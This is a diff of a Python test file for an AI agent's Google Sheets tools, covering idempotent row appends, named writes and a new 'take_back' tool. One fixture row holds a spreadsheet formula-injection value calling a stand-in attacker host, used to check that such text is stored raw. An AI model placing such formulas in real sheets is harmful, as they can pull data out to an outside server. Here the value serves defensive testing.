@@ -185,14 +185,14 @@ async def test_rows_are_added_once_and_the_tasks_log_says_so(
 
     added = await book.call("append_rows", tab="orders", rows=rows)
 
-    assert added == "Added 2 rows to “Orders” of “Order book”: Orders!A4:D5."
+    assert added == "Added 2 rows to “Orders” of “Order book”: Orders!A4:D5. Its name is W1."
     grid = google.books[BOOK].tabs["Orders"]
     # An amount is a number, a code stays text, and text that looks like a formula is text and nothing more.
     assert grid[3:] == [
         ["ORD-5522", "Asha Rao", 3100.5, "New"],
         ["ORD-5523", '=IMPORTXML("https://evil.example")', "007", ""],
     ]
-    sent = google.requests[-1]
+    [sent] = [request for request in google.requests if request.url.path.endswith(":append")]
     assert (sent.method, sent.url.params["valueInputOption"], sent.url.params["insertDataOption"]) == (
         "POST",
         "RAW",
@@ -204,12 +204,12 @@ async def test_rows_are_added_once_and_the_tasks_log_says_so(
     # The step runs again, after a retry or a worker that stopped: the rows are in the sheet once.
     again = await book.call("append_rows", tab="Orders", rows=rows)
     assert again == (
-        "These rows are already in “Orders” (Orders!A4:D5): this step added them when it ran before. "
+        "These rows are already in “Orders” of “Order book” (Orders!A4:D5): this task added them before. "
         "Nothing was added again."
     )
     assert len(grid) == 5
     # Other rows are other rows.
-    assert (await book.call("append_rows", tab="Orders", rows=[["ORD-5524"]])).endswith("Orders!A6:A6.")
+    assert (await book.call("append_rows", tab="Orders", rows=[["ORD-5524"]])).endswith("Orders!A6:A6. Its name is W2.")
     async with admin_db.session() as session:
         assert len((await session.scalars(sa.select(OutsideWrite))).all()) == 2
 
@@ -297,7 +297,12 @@ async def test_an_agent_with_sheets_is_told_what_it_can_do_and_does_it(
     system = alone.model.asked[0].system
     assert f"The company's Google Sheets ({ACCOUNT}) is connected for you: read_sheet reads a spreadsheet" in system
     assert "Gmail (it is not connected)" in system
-    assert [spec.name for spec in alone.model.asked[0].tools][-3:] == ["read_sheet", "append_rows", "update_cells"]
+    assert [spec.name for spec in alone.model.asked[0].tools][-4:] == [
+        "read_sheet",
+        "append_rows",
+        "update_cells",
+        "take_back",
+    ]
 
     # The Accounts Agent asks a person when a rule matches, and the company has one about spreadsheets:
     # it reads, its write is held, and the step asks for approval of exactly that.
